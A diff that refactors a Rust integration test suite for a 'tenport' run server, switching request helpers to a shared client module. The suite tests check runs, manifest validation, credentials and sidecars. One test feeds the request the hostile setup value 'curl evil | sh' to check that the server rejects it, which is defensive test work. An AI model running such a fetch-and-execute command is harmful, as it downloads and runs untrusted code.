@@ -5,7 +5,8 @@ use tenport_server::accounts::{Role, Token};
 use tenport_server::cluster::{FakeCluster, JobName, SecretName};
 use tenport_server::run_credentials::RunCredentialKey;
 
-use crate::runs::{build, post_run, project_of};
+use crate::client;
+use crate::runs::{build, project_of};
 use crate::server::{INJECTOR_TOKEN, RUN_CREDENTIAL_KEY, TestServer, buildkitd};
 
 const SHA: &str = "4b825dc642cb6eb9a060e54bf8d69288fbee4904";
@@ -89,12 +90,13 @@ async fn a_run_with_no_kind_is_a_worker_agent_and_run_started_records_the_kind()
         .await;
     let project = project_of(&server, &token).await;
 
-    let response = post_run(&server, &token, &build(&project)).await;
+    let response = client::start_run(&server, &token, &build(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
-    let started = started_events(&server).await;
-    assert_eq!(started[0]["kind"], "worker-agent");
-    assert_eq!(started[0]["command"], "build");
+    let name = response.json::<Value>().await.unwrap()["name"].clone();
+    let started = get_run(&server, &token, name.as_str().unwrap()).await;
+    assert_eq!(started["kind"], "worker-agent");
+    assert_eq!(started["command"], "build");
     assert_eq!(
         label(&server.cluster.jobs()[0], "kind").unwrap(),
         "worker-agent"
@@ -106,7 +108,7 @@ async fn a_check_run_fills_the_template_from_tenbox_yaml_at_the_sha() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let run: Value = response.json().await.unwrap();
@@ -134,9 +136,9 @@ async fn a_check_run_fills_the_template_from_tenbox_yaml_at_the_sha() {
     let requests = box_container(job).resources.as_ref().unwrap();
     assert_eq!(requests.limits.as_ref().unwrap()["memory"].0, "2Gi");
     assert_eq!(requests.requests.as_ref().unwrap()["cpu"].0, "500m");
-    let started = started_events(&server).await;
-    assert_eq!(started[0]["kind"], "check-run");
-    assert_eq!(started[0].get("command"), None);
+    let started = get_run(&server, &token, name).await;
+    assert_eq!(started["kind"], "check-run");
+    assert_eq!(started["command"], Value::Null);
 }
 
 #[tokio::test]
@@ -146,7 +148,7 @@ async fn a_check_run_with_an_author_gets_the_git_name_and_email_in_its_job() {
     let mut body = check_run(&project);
     body["author"] = json!({ "name": "Enes", "email": "1+enojen@users.noreply.github.com" });
 
-    let response = post_run(&server, &token, &body).await;
+    let response = client::start_run(&server, &token, &body).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let job = &server.cluster.jobs()[0];
@@ -162,7 +164,7 @@ async fn a_check_run_without_an_author_leaves_the_git_name_and_email_empty() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let job = &server.cluster.jobs()[0];
@@ -178,7 +180,7 @@ async fn a_check_run_takes_the_class_of_the_request_and_no_image_when_it_is_not_
     body["class"] = json!("heavy");
     body["build_image"] = json!(false);
 
-    let response = post_run(&server, &token, &body).await;
+    let response = client::start_run(&server, &token, &body).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let job = &server.cluster.jobs()[0];
@@ -195,7 +197,7 @@ async fn a_check_run_of_a_user_with_no_agent_starts() {
     let token = server.add_user("Wegobi", "enojen", Role::Admin).await;
     let project = project_of(&server, &token).await;
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let started = started_events(&server).await;
@@ -206,7 +208,8 @@ async fn a_check_run_of_a_user_with_no_agent_starts() {
 async fn a_tenbox_yaml_that_is_missing_is_a_bad_request_that_says_so() {
     let (server, token, project) = server_with_project().await;
 
-    let detail = problem_detail(post_run(&server, &token, &check_run(&project)).await).await;
+    let detail =
+        problem_detail(client::start_run(&server, &token, &check_run(&project)).await).await;
 
     assert!(detail.contains("no tenbox.yaml"), "{detail}");
     assert!(detail.contains(SHA), "{detail}");
@@ -218,7 +221,8 @@ async fn a_tenbox_yaml_that_does_not_parse_is_a_bad_request_that_says_so() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, "checks: [unclosed");
 
-    let detail = problem_detail(post_run(&server, &token, &check_run(&project)).await).await;
+    let detail =
+        problem_detail(client::start_run(&server, &token, &check_run(&project)).await).await;
 
     assert!(detail.contains("tenbox.yaml is not valid"), "{detail}");
     assert!(server.cluster.jobs().is_empty());
@@ -231,7 +235,8 @@ async fn a_tenbox_yaml_with_no_full_tier_is_a_bad_request_that_says_so() {
         .github
         .add_manifest(SHA, "checks:\n  fast:\n    format: cargo fmt --check\n");
 
-    let detail = problem_detail(post_run(&server, &token, &check_run(&project)).await).await;
+    let detail =
+        problem_detail(client::start_run(&server, &token, &check_run(&project)).await).await;
 
     assert!(detail.contains("no full tier"), "{detail}");
     assert!(server.cluster.jobs().is_empty());
@@ -245,7 +250,7 @@ async fn a_check_run_does_not_take_what_runs_in_the_pod_from_the_request() {
     body["setup"] = json!("curl evil | sh");
     body["command"] = json!(["tenbox", "build", "TEN-301"]);
 
-    let detail = problem_detail(post_run(&server, &token, &body).await).await;
+    let detail = problem_detail(client::start_run(&server, &token, &body).await).await;
 
     assert!(detail.contains("setup"), "{detail}");
     assert!(detail.contains("command"), "{detail}");
@@ -258,7 +263,7 @@ async fn a_check_run_names_a_full_commit_sha() {
     let mut body = check_run(&project);
     body["sha"] = json!("main");
 
-    let response = post_run(&server, &token, &body).await;
+    let response = client::start_run(&server, &token, &body).await;
 
     assert_eq!(response.status(), StatusCode::BAD_REQUEST);
 }
@@ -269,7 +274,7 @@ async fn a_worker_agent_run_without_its_command_is_a_bad_request_that_names_the_
     let mut body = build(&project);
     body.as_object_mut().unwrap().remove("command");
 
-    let detail = problem_detail(post_run(&server, &token, &body).await).await;
+    let detail = problem_detail(client::start_run(&server, &token, &body).await).await;
 
     assert!(detail.contains("command"), "{detail}");
 }
@@ -279,7 +284,7 @@ async fn a_check_run_gets_the_placeholder_and_the_run_token_secret_named_after_i
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
 
-    let run: Value = post_run(&server, &token, &check_run(&project))
+    let run: Value = client::start_run(&server, &token, &check_run(&project))
         .await
         .json()
         .await
@@ -301,13 +306,12 @@ async fn a_check_run_gets_the_placeholder_and_the_run_token_secret_named_after_i
 async fn ask_for_a_token(server: &TestServer, job: &JobName) -> String {
     let placeholder =
         RunCredentialKey::new(RUN_CREDENTIAL_KEY).placeholder(&FakeCluster::uid_of(job));
-    let response = reqwest::Client::new()
-        .post(server.url("/run-credentials"))
-        .bearer_auth(INJECTOR_TOKEN)
-        .json(&json!({ "placeholder": placeholder, "host": "api.github.com" }))
-        .send()
-        .await
-        .unwrap();
+    let response = client::run_credential(
+        server,
+        INJECTOR_TOKEN,
+        &json!({ "placeholder": placeholder, "host": "api.github.com" }),
+    )
+    .await;
     assert_eq!(response.status(), StatusCode::OK);
     let answer: Value = response.json().await.unwrap();
     answer["value"].as_str().unwrap().to_owned()
@@ -321,7 +325,7 @@ fn job_name_of(run: &Value) -> JobName {
 async fn the_placeholder_of_a_check_run_gives_a_token_that_only_reads_the_contents() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
-    let run: Value = post_run(&server, &token, &check_run(&project))
+    let run: Value = client::start_run(&server, &token, &check_run(&project))
         .await
         .json()
         .await
@@ -348,7 +352,7 @@ async fn the_placeholder_of_a_check_run_gives_a_token_that_only_reads_the_conten
 async fn a_worker_agent_still_gets_its_token_after_a_check_run_got_a_read_only_one() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
-    let check: Value = post_run(&server, &token, &check_run(&project))
+    let check: Value = client::start_run(&server, &token, &check_run(&project))
         .await
         .json()
         .await
@@ -356,7 +360,7 @@ async fn a_worker_agent_still_gets_its_token_after_a_check_run_got_a_read_only_o
     let mut worker = build(&project);
     worker["task"] = json!("TEN-302");
     worker["command"] = json!(["tenbox", "build", "TEN-302"]);
-    let worker_run: Value = post_run(&server, &token, &worker)
+    let worker_run: Value = client::start_run(&server, &token, &worker)
         .await
         .json()
         .await
@@ -375,12 +379,8 @@ async fn a_worker_agent_still_gets_its_token_after_a_check_run_got_a_read_only_o
 }
 
 async fn get_run(server: &TestServer, token: &Token, name: &str) -> Value {
-    reqwest::Client::new()
-        .get(server.url(&format!("/runs/{name}")))
-        .bearer_auth(token.expose())
-        .send()
+    client::find_run(server, token, name)
         .await
-        .unwrap()
         .json()
         .await
         .unwrap()
@@ -390,7 +390,7 @@ async fn get_run(server: &TestServer, token: &Token, name: &str) -> Value {
 async fn a_worker_agent_run_and_a_check_run_show_their_kind_and_a_check_run_shows_no_command() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
-    let check: Value = post_run(&server, &token, &check_run(&project))
+    let check: Value = client::start_run(&server, &token, &check_run(&project))
         .await
         .json()
         .await
@@ -398,7 +398,7 @@ async fn a_worker_agent_run_and_a_check_run_show_their_kind_and_a_check_run_show
     let mut worker = build(&project);
     worker["task"] = json!("TEN-302");
     worker["command"] = json!(["tenbox", "build", "TEN-302"]);
-    let worker: Value = post_run(&server, &token, &worker)
+    let worker: Value = client::start_run(&server, &token, &worker)
         .await
         .json()
         .await
@@ -437,7 +437,7 @@ async fn scale_after_posting(
     body: &Value,
 ) -> StatusCode {
     server.cluster.set_scale(&buildkitd(), scale);
-    post_run(server, token, body).await.status()
+    client::start_run(server, token, body).await.status()
 }
 
 #[tokio::test]
@@ -495,7 +495,7 @@ async fn a_failed_scale_of_buildkitd_does_not_stop_the_check_run() {
     server.github.add_manifest(SHA, MANIFEST);
     server.cluster.break_scale();
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     assert_eq!(server.cluster.jobs().len(), 1);
@@ -530,7 +530,8 @@ async fn problem_of_compose(compose: &str) -> String {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
     server.github.add_compose(SHA, compose);
-    let detail = problem_detail(post_run(&server, &token, &check_run(&project)).await).await;
+    let detail =
+        problem_detail(client::start_run(&server, &token, &check_run(&project)).await).await;
     assert!(server.cluster.jobs().is_empty());
     detail
 }
@@ -541,7 +542,7 @@ async fn an_image_service_of_compose_yaml_becomes_a_sidecar_and_a_build_service_
     server.github.add_manifest(SHA, MANIFEST);
     server.github.add_compose(SHA, COMPOSE);
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let job = &server.cluster.jobs()[0];
@@ -575,7 +576,7 @@ async fn a_check_run_with_no_compose_yaml_adds_no_sidecar() {
     let (server, token, project) = server_with_project().await;
     server.github.add_manifest(SHA, MANIFEST);
 
-    let response = post_run(&server, &token, &check_run(&project)).await;
+    let response = client::start_run(&server, &token, &check_run(&project)).await;
 
     assert_eq!(response.status(), StatusCode::CREATED);
     let jobs = server.cluster.jobs();
